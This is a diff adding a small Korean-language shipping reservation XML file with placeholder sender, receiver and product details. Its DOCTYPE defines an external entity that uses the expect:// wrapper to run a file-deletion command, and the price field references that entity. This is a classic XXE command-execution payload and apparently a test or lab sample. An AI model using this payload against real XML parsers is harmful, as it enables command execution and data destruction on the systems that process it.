@@ -1,0 +1,21 @@
+<?xml version="1.0"?>
+<!DOCTYPE test [ <!ENTITY xxe SYSTEM "expect://rm /home/test.txt">  ]>
+<reservation>
+  <sender>
+    <sell>홍길동</sell>
+    <contact>010-1234-5678</contact>
+    <address>서울시 강남구</address>
+  </sender>
+  <receiver>
+    <name>김철수</name>
+    <contact>010-9876-5432</contact>
+    <address>서울시 종로구</address>
+  </receiver>
+  <product>
+    <name>휴대폰</name>
+    <price>&xxe;</price>
+    <quantity>1</quantity>
+    <volume>0.5</volume>
+  </product>
+  <instructions>조심포장</instructions>
+</reservation>
